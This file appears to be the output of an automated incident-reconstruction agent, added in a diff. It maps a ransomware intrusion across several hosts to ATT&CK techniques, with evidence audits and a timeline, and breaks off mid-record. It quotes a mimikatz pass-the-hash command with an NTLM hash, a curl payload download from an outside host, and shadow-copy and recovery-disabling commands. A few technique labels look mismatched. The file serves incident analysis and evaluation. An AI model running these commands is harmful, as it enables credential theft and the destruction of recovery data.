@@ -1,0 +1,2737 @@
+{
+  "incident_summary": "Credential dumping from LSASS on a workstation enabled PsExec lateral movement to a jump server, followed by malicious tool download via curl, PowerShell execution, ransomware payload deployment, shadow‑copy deletion, recovery‑setting tampering, and repeated attempts to steal Azure AD Primary Refresh Tokens on multiple hosts.",
+  "attack_chain": [
+    {
+      "step_id": "S1",
+      "order": 1,
+      "attack_step": "Dump LSASS credentials",
+      "step_description": "Mimikatz accessed LSASS memory on vnevado-win10v to extract clear‑text credentials.",
+      "tactic": "Credential Access",
+      "technique_id": "T1003",
+      "technique_name": "OS Credential Dumping",
+      "entities": {
+        "files": [
+          "mimikatz.exe"
+        ],
+        "processes": [
+          "mimikatz.exe privilege::debug sekurlsa::pth /user:fk8mq /ntlm:..."
+        ],
+        "hosts": [
+          "vnevado-win10v.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": [
+          "tgs2z"
+        ]
+      },
+      "supporting_evidence": [
+        "E0007",
+        "E0012"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S2",
+      "order": 2,
+      "attack_step": "Lateral movement via PsExec",
+      "step_description": "The attacker used PsExec from vnevado-win10v to launch a command on the jump server (vnevado-jumpv).",
+      "tactic": "Lateral Movement",
+      "technique_id": "T1021.002",
+      "technique_name": "Remote Services: SMB/Windows Admin Shares (PsExec)",
+      "entities": {
+        "files": [],
+        "processes": [
+          "PsExec"
+        ],
+        "hosts": [
+          "vnevado-win10v.vnevado.alpineskihouse.co",
+          "vnevado-jumpv.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": [
+          "tgs2z"
+        ]
+      },
+      "supporting_evidence": [
+        "E0015"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S3",
+      "order": 3,
+      "attack_step": "Download malicious payload via curl",
+      "step_description": "A curl command fetched a malicious file from http://vectorsandarrows.com onto vnevado-win10s.",
+      "tactic": "Defense Evasion",
+      "technique_id": "T1105",
+      "technique_name": "Ingress Tool Transfer",
+      "entities": {
+        "files": [],
+        "processes": [
+          "curl http://vectorsandarrows.com"
+        ],
+        "hosts": [
+          "vnevado-win10s.vnevado.alpineskihouse.co"
+        ],
+        "urls": [
+          "http://vectorsandarrows.com"
+        ],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0028",
+        "E0035"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S4",
+      "order": 4,
+      "attack_step": "Execute downloaded payload with PowerShell",
+      "step_description": "PowerShell invoked the previously downloaded file, establishing a foothold on vnevado-win10s.",
+      "tactic": "Execution",
+      "technique_id": "T1059.001",
+      "technique_name": "PowerShell",
+      "entities": {
+        "files": [],
+        "processes": [
+          "powershell -file <downloaded_file>"
+        ],
+        "hosts": [
+          "vnevado-win10s.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0035"
+      ],
+      "confidence": "medium"
+    },
+    {
+      "step_id": "S5",
+      "order": 5,
+      "attack_step": "Delete shadow copies on vnevado-win10r",
+      "step_description": "The attacker used VSSAdmin/WMI to delete all volume shadow copies, removing recovery points.",
+      "tactic": "Impact",
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "entities": {
+        "files": [],
+        "processes": [
+          "vssadmin Delete Shadows /All /Quiet"
+        ],
+        "hosts": [
+          "vnevado-win10r.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0031"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S6",
+      "order": 6,
+      "attack_step": "Tamper recovery settings on vnevado-win10r",
+      "step_description": "System recovery was disabled via reagentc, preventing automatic recovery after encryption.",
+      "tactic": "Impact",
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "entities": {
+        "files": [],
+        "processes": [
+          "reagentc /disable",
+          "reagentc /disable /del"
+        ],
+        "hosts": [
+          "vnevado-win10r.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0029"
+      ],
+      "confidence": "medium"
+    },
+    {
+      "step_id": "S7",
+      "order": 7,
+      "attack_step": "Attempt to access Primary Refresh Token on vnevado-win10v",
+      "step_description": "Alert indicates a possible read of the Azure AD PRT on the initial workstation.",
+      "tactic": "Credential Access",
+      "technique_id": "UNKNOWN",
+      "technique_name": "UNKNOWN",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win10v.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0001"
+      ],
+      "confidence": "low"
+    },
+    {
+      "step_id": "S8",
+      "order": 8,
+      "attack_step": "Attempt to access Primary Refresh Token on vnevado-win10s",
+      "step_description": "Alert shows a PRT read attempt on the server where curl was executed.",
+      "tactic": "Credential Access",
+      "technique_id": "UNKNOWN",
+      "technique_name": "UNKNOWN",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win10s.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0037"
+      ],
+      "confidence": "low"
+    },
+    {
+      "step_id": "S9",
+      "order": 9,
+      "attack_step": "Attempt to access Primary Refresh Token on vnevado-win10r",
+      "step_description": "PRT read attempt observed on the host where shadow copies were deleted.",
+      "tactic": "Credential Access",
+      "technique_id": "UNKNOWN",
+      "technique_name": "UNKNOWN",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win10r.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0038"
+      ],
+      "confidence": "low"
+    },
+    {
+      "step_id": "S10",
+      "order": 10,
+      "attack_step": "Malware detected during lateral movement on vnevado-win10r",
+      "step_description": "Defender flagged malicious activity while the attacker moved laterally to the host.",
+      "tactic": "Execution",
+      "technique_id": "UNKNOWN",
+      "technique_name": "UNKNOWN",
+      "entities": {
+        "files": [],
+        "processes": [
+          "<malware process>"
+        ],
+        "hosts": [
+          "vnevado-win10r.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0039"
+      ],
+      "confidence": "medium"
+    },
+    {
+      "step_id": "S11",
+      "order": 11,
+      "attack_step": "Ransomware payload remotely launched on vnevado-win11t",
+      "step_description": "A ransomware executable was launched on the Windows 11 host.",
+      "tactic": "Impact",
+      "technique_id": "T1486",
+      "technique_name": "Data Encrypted for Impact",
+      "entities": {
+        "files": [],
+        "processes": [
+          "ransomware payload"
+        ],
+        "hosts": [
+          "vnevado-win11t.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0017"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S12",
+      "order": 12,
+      "attack_step": "Ransomware payload remotely launched on vnevado-win11u",
+      "step_description": "A ransomware executable was launched on another Windows 11 host.",
+      "tactic": "Impact",
+      "technique_id": "T1486",
+      "technique_name": "Data Encrypted for Impact",
+      "entities": {
+        "files": [],
+        "processes": [
+          "ransomware payload"
+        ],
+        "hosts": [
+          "vnevado-win11u.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": [
+          "dp5hn"
+        ]
+      },
+      "supporting_evidence": [
+        "E0023"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S13",
+      "order": 13,
+      "attack_step": "Delete shadow copies on vnevado-win11t",
+      "step_description": "VSSAdmin was used to delete all shadow copies on the Windows 11 host.",
+      "tactic": "Impact",
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "entities": {
+        "files": [],
+        "processes": [
+          "vssadmin Delete Shadows /All /Quiet"
+        ],
+        "hosts": [
+          "vnevado-win11t.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0054",
+        "E0065"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S14",
+      "order": 14,
+      "attack_step": "Tamper recovery settings on vnevado-win11t",
+      "step_description": "System recovery was disabled on the Windows 11 host via reagentc commands.",
+      "tactic": "Impact",
+      "technique_id": "T1490",
+      "technique_name": "Inhibit System Recovery",
+      "entities": {
+        "files": [],
+        "processes": [
+          "reagentc /disable",
+          "reagentc /disable /del"
+        ],
+        "hosts": [
+          "vnevado-win11t.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0016"
+      ],
+      "confidence": "high"
+    },
+    {
+      "step_id": "S15",
+      "order": 15,
+      "attack_step": "Command and Control traffic blocked on vnevado-win11t",
+      "step_description": "Defender blocked outbound C2 communications from the compromised Windows 11 host.",
+      "tactic": "Command and Control",
+      "technique_id": "UNKNOWN",
+      "technique_name": "UNKNOWN",
+      "entities": {
+        "files": [],
+        "processes": [],
+        "hosts": [
+          "vnevado-win11t.vnevado.alpineskihouse.co"
+        ],
+        "urls": [],
+        "accounts": []
+      },
+      "supporting_evidence": [
+        "E0051"
+      ],
+      "confidence": "low"
+    }
+  ],
+  "causal_edges": [
+    {
+      "source": "S1",
+      "target": "S2",
+      "relation": "enables",
+      "supporting_evidence": [
+        "E0015"
+      ]
+    },
+    {
+      "source": "S2",
+      "target": "S3",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0028"
+      ]
+    },
+    {
+      "source": "S3",
+      "target": "S4",
+      "relation": "enables",
+      "supporting_evidence": [
+        "E0035"
+      ]
+    },
+    {
+      "source": "S4",
+      "target": "S5",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0031"
+      ]
+    },
+    {
+      "source": "S5",
+      "target": "S6",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0029"
+      ]
+    },
+    {
+      "source": "S6",
+      "target": "S7",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0001"
+      ]
+    },
+    {
+      "source": "S7",
+      "target": "S8",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0037"
+      ]
+    },
+    {
+      "source": "S8",
+      "target": "S9",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0038"
+      ]
+    },
+    {
+      "source": "S9",
+      "target": "S10",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0039"
+      ]
+    },
+    {
+      "source": "S10",
+      "target": "S11",
+      "relation": "enables",
+      "supporting_evidence": [
+        "E0017"
+      ]
+    },
+    {
+      "source": "S11",
+      "target": "S12",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0023"
+      ]
+    },
+    {
+      "source": "S12",
+      "target": "S13",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0054"
+      ]
+    },
+    {
+      "source": "S13",
+      "target": "S14",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0016"
+      ]
+    },
+    {
+      "source": "S14",
+      "target": "S15",
+      "relation": "temporal_after",
+      "supporting_evidence": [
+        "E0051"
+      ]
+    }
+  ],
+  "metadata": {
+    "system": "AGENTIC_ECRAG",
+    "agentic": true,
+    "controller_version": "agentic_reconstruction_v3",
+    "working_memory_mode": "structured_attack_chain",
+    "memory_compression": "on",
+    "memory_token_budget": 12000,
+    "memory_budget_note": {
+      "enabled": true,
+      "memory_compression": "on",
+      "memory_token_budget": 12000,
+      "approx_tokens_used": 11957,
+      "raw_observation_tokens_estimate": 73662,
+      "dedup_savings_tokens_estimate": 61705,
+      "clipped_observation_count": 23,
+      "query_history_count": 23,
+      "unique_evidence_count": 68,
+      "full_card_count": 32,
+      "summarized_card_count": 13,
+      "omitted_card_count": 23
+    },
+    "oracle_mode": "none",
+    "agent_method": "reflection",
+    "action_mode": "typed",
+    "investigation_memory": true,
+    "support_audit": true,
+    "support_audit_note": {
+      "observed_evidence_count": 68,
+      "chain_status": "has_chain",
+      "missing_chain_with_observed_evidence": false,
+      "cited_observed_evidence_count": 17,
+      "unused_observed_evidence_count": 51,
+      "steps": [
+        {
+          "step_id": "S1",
+          "order": 1,
+          "claim": "Dump LSASS credentials",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0007",
+            "E0012"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S2",
+          "order": 2,
+          "claim": "Lateral movement via PsExec",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0015"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S3",
+          "order": 3,
+          "claim": "Download malicious payload via curl",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0028",
+            "E0035"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S4",
+          "order": 4,
+          "claim": "Execute downloaded payload with PowerShell",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0035"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S5",
+          "order": 5,
+          "claim": "Delete shadow copies on vnevado-win10r",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0031"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S6",
+          "order": 6,
+          "claim": "Tamper recovery settings on vnevado-win10r",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0029"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S7",
+          "order": 7,
+          "claim": "Attempt to access Primary Refresh Token on vnevado-win10v",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0001"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S8",
+          "order": 8,
+          "claim": "Attempt to access Primary Refresh Token on vnevado-win10s",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0037"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S9",
+          "order": 9,
+          "claim": "Attempt to access Primary Refresh Token on vnevado-win10r",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0038"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S10",
+          "order": 10,
+          "claim": "Malware detected during lateral movement on vnevado-win10r",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0039"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S11",
+          "order": 11,
+          "claim": "Ransomware payload remotely launched on vnevado-win11t",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0017"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S12",
+          "order": 12,
+          "claim": "Ransomware payload remotely launched on vnevado-win11u",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0023"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S13",
+          "order": 13,
+          "claim": "Delete shadow copies on vnevado-win11t",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0054",
+            "E0065"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S14",
+          "order": 14,
+          "claim": "Tamper recovery settings on vnevado-win11t",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0016"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "step_id": "S15",
+          "order": 15,
+          "claim": "Command and Control traffic blocked on vnevado-win11t",
+          "support_status": "weak_single_evidence",
+          "supporting_evidence": [
+            "E0051"
+          ],
+          "unobserved_evidence": []
+        }
+      ],
+      "edges": [
+        {
+          "source": "S1",
+          "target": "S2",
+          "relation": "enables",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0015"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S2",
+          "target": "S3",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0028"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S3",
+          "target": "S4",
+          "relation": "enables",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0035"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S4",
+          "target": "S5",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0031"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S5",
+          "target": "S6",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0029"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S6",
+          "target": "S7",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0001"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S7",
+          "target": "S8",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0037"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S8",
+          "target": "S9",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0038"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S9",
+          "target": "S10",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0039"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S10",
+          "target": "S11",
+          "relation": "enables",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0017"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S11",
+          "target": "S12",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0023"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S12",
+          "target": "S13",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0054"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S13",
+          "target": "S14",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0016"
+          ],
+          "unobserved_evidence": []
+        },
+        {
+          "source": "S14",
+          "target": "S15",
+          "relation": "temporal_after",
+          "support_status": "supported",
+          "supporting_evidence": [
+            "E0051"
+          ],
+          "unobserved_evidence": []
+        }
+      ],
+      "unsupported_step_count": 0
+    },
+    "investigation_memory_note": {
+      "entity_memory": {
+        "hosts": [],
+        "accounts": [
+          {
+            "value": "user",
+            "evidence_ids": [
+              "E0002",
+              "E0003",
+              "E0007",
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012"
+            ],
+            "count": 18
+          }
+        ],
+        "files": [],
+        "processes": [],
+        "urls": [],
+        "ips": [
+          {
+            "value": "99.83.111.100",
+            "evidence_ids": [
+              "E0015",
+              "E0017",
+              "E0018",
+              "E0019",
+              "E0020",
+              "E0021",
+              "E0022",
+              "E0023"
+            ],
+            "count": 18
+          },
+          {
+            "value": "107.224.99.179",
+            "evidence_ids": [
+              "E0001",
+              "E0004",
+              "E0005",
+              "E0006",
+              "E0007",
+              "E0008",
+              "E0009",
+              "E0010"
+            ],
+            "count": 13
+          },
+          {
+            "value": "198.43.121.209",
+            "evidence_ids": [
+              "E0032",
+              "E0034",
+              "E0046",
+              "E0060"
+            ],
+            "count": 4
+          },
+          {
+            "value": "141.216.110.153",
+            "evidence_ids": [
+              "E0015"
+            ],
+            "count": 1
+          },
+          {
+            "value": "38.142.109.10",
+            "evidence_ids": [
+              "E0042"
+            ],
+            "count": 1
+          },
+          {
+            "value": "83.162.58.168",
+            "evidence_ids": [
+              "E0041"
+            ],
+            "count": 1
+          }
+        ],
+        "ports": [],
+        "paths": [
+          {
+            "value": "//vectorsandarrows.com",
+            "evidence_ids": [
+              "E0025",
+              "E0026",
+              "E0028",
+              "E0030",
+              "E0035",
+              "E0036",
+              "E0039",
+              "E0040"
+            ],
+            "count": 17
+          },
+          {
+            "value": "/all",
+            "evidence_ids": [
+              "E0025",
+              "E0026",
+              "E0028",
+              "E0030",
+              "E0031",
+              "E0033",
+              "E0043",
+              "E0045"
+            ],
+            "count": 12
+          },
+          {
+            "value": "/set",
+            "evidence_ids": [
+              "E0025",
+              "E0026",
+              "E0028",
+              "E0030",
+              "E0043",
+              "E0045",
+              "E0055",
+              "E0057"
+            ],
+            "count": 8
+          },
+          {
+            "value": "/domain",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012",
+              "E0013",
+              "E0014"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/ntlm",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012",
+              "E0013",
+              "E0014"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/run",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012",
+              "E0013",
+              "E0014"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/user",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012",
+              "E0013",
+              "E0014"
+            ],
+            "count": 7
+          },
+          {
+            "value": "//security.microsoft.com/threatanalytics3/05658b6c-dc62-496d-ad3c-c6a795a33c27/analystreport",
+            "evidence_ids": [
+              "E0017",
+              "E0019",
+              "E0023",
+              "E0058",
+              "E0065",
+              "E0066"
+            ],
+            "count": 6
+          },
+          {
+            "value": "//security.microsoft.com/threatanalytics3/c6674205-df28-453a-9e42-0010b7979bdd/overview",
+            "evidence_ids": [
+              "E0031",
+              "E0033",
+              "E0047",
+              "E0059",
+              "E0065",
+              "E0066"
+            ],
+            "count": 6
+          },
+          {
+            "value": "//secur",
+            "evidence_ids": [
+              "E0001",
+              "E0037",
+              "E0038",
+              "E0049",
+              "E0061"
+            ],
+            "count": 5
+          },
+          {
+            "value": "//vnevado-jumpv",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0012"
+            ],
+            "count": 4
+          },
+          {
+            "value": "//security.microsoft.com/threatanalytics3/4f60801d-912e-4bcb-91b2-f46879c8a7",
+            "evidence_ids": [
+              "E0002",
+              "E0003"
+            ],
+            "count": 2
+          }
+        ],
+        "endpoints": [
+          {
+            "value": "//vectorsandarrows.com",
+            "evidence_ids": [
+              "E0025",
+              "E0026",
+              "E0028",
+              "E0030",
+              "E0035",
+              "E0036",
+              "E0039",
+              "E0040"
+            ],
+            "count": 17
+          },
+          {
+            "value": "/all",
+            "evidence_ids": [
+              "E0025",
+              "E0026",
+              "E0028",
+              "E0030",
+              "E0031",
+              "E0033",
+              "E0043",
+              "E0045"
+            ],
+            "count": 12
+          },
+          {
+            "value": "/set",
+            "evidence_ids": [
+              "E0025",
+              "E0026",
+              "E0028",
+              "E0030",
+              "E0043",
+              "E0045",
+              "E0055",
+              "E0057"
+            ],
+            "count": 8
+          },
+          {
+            "value": "/domain:vnevado.alpineskihouse.co",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012",
+              "E0013",
+              "E0014"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/run:..",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012",
+              "E0013",
+              "E0014"
+            ],
+            "count": 7
+          },
+          {
+            "value": "/user:fk8mq",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012",
+              "E0013",
+              "E0014"
+            ],
+            "count": 7
+          },
+          {
+            "value": "//security.microsoft.com/threatanalytics3/05658b6c-dc62-496d-ad3c-c6a795a33c27/analystreport",
+            "evidence_ids": [
+              "E0017",
+              "E0019",
+              "E0023",
+              "E0058",
+              "E0065",
+              "E0066"
+            ],
+            "count": 6
+          },
+          {
+            "value": "//security.microsoft.com/threatanalytics3/c6674205-df28-453a-9e42-0010b7979bdd/overview",
+            "evidence_ids": [
+              "E0031",
+              "E0033",
+              "E0047",
+              "E0059",
+              "E0065",
+              "E0066"
+            ],
+            "count": 6
+          },
+          {
+            "value": "/ntlm:96def1a633fc6790124d5f8fe21cc72b",
+            "evidence_ids": [
+              "E0009",
+              "E0010",
+              "E0011",
+              "E0012",
+              "E0013",
+              "E0014"
+            ],
+            "count": 6
+          },
+          {
+            "value": "//secur",
+            "evidence_ids": [
+              "E0001",
+              "E0037",
+              "E0038",
+              "E0049",
+              "E0061"
+            ],
+            "count": 5
+          },
+          {
+            "value": "//vnevado-jumpv",
+            "evidence_ids": [
+              "E0008",
+              "E0009",
+              "E0010",
+              "E0012"
+            ],
+            "count": 4
+          },
+          {
+            "value": "//security.microsoft.com/threatanalytics3/4f60801d-912e-4bcb-91b2-f46879c8a7",
+            "evidence_ids": [
+              "E0002",
+              "E0003"
+            ],
+            "count": 2
+          }
+        ],
+        "syscalls": []
+      },
+      "timeline": [
+        {
+          "evidence_id": "E0045",
+          "timestamp": "2024-06-20 09:29:38.771151+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0046",
+          "timestamp": "2024-06-20 09:29:42.634113+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0047",
+          "timestamp": "2024-06-20 09:29:42.817642+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0048",
+          "timestamp": "2024-06-20 09:29:43.769454+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0049",
+          "timestamp": "2024-06-20 09:29:49.611073+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0050",
+          "timestamp": "2024-06-20 09:29:51.073102+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0051",
+          "timestamp": "2024-06-20 09:29:51.087793+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0052",
+          "timestamp": "2024-06-20 09:29:51.087793+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0053",
+          "timestamp": "2024-06-20 09:31:59.512161+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0054",
+          "timestamp": "2024-06-20 09:31:59.512161+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0055",
+          "timestamp": "2024-06-20 09:31:59.640474+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0056",
+          "timestamp": "2024-06-20 09:32:00.329557+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0057",
+          "timestamp": "2024-06-20 09:32:00.333367+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0058",
+          "timestamp": "2024-06-20 09:32:01.895895+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0059",
+          "timestamp": "2024-06-20 09:32:04.988651+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0060",
+          "timestamp": "2024-06-20 09:32:05.060115+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0061",
+          "timestamp": "2024-06-20 09:32:12.479136+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0062",
+          "timestamp": "2024-06-20 09:32:14.128549+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0063",
+          "timestamp": "2024-06-20 09:32:14.128549+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0064",
+          "timestamp": "2024-06-20 09:32:19.589047+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0065",
+          "timestamp": "2024-06-20 09:32:20.289101+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0066",
+          "timestamp": "2024-06-20 09:34:37.301293+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0067",
+          "timestamp": "2024-06-20 09:34:37.973758+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        },
+        {
+          "evidence_id": "E0068",
+          "timestamp": "2024-06-20 09:35:41.444902+00:00",
+          "card_type": "log_observation",
+          "source_type": "excytin_security_alert_graph",
+          "summary": ""
+        }
+      ],
+      "hypothesis_memory": [
+        {
+          "step_id": "S1",
+          "claim": "Dump LSASS credentials",
+          "status": "supported",
+          "evidence_ids": [
+            "E0007",
+            "E0012"
+          ]
+        },
+        {
+          "step_id": "S2",
+          "claim": "Lateral movement via PsExec",
+          "status": "weak_single_evidence",
+          "evidence_ids": [
+            "E0015"
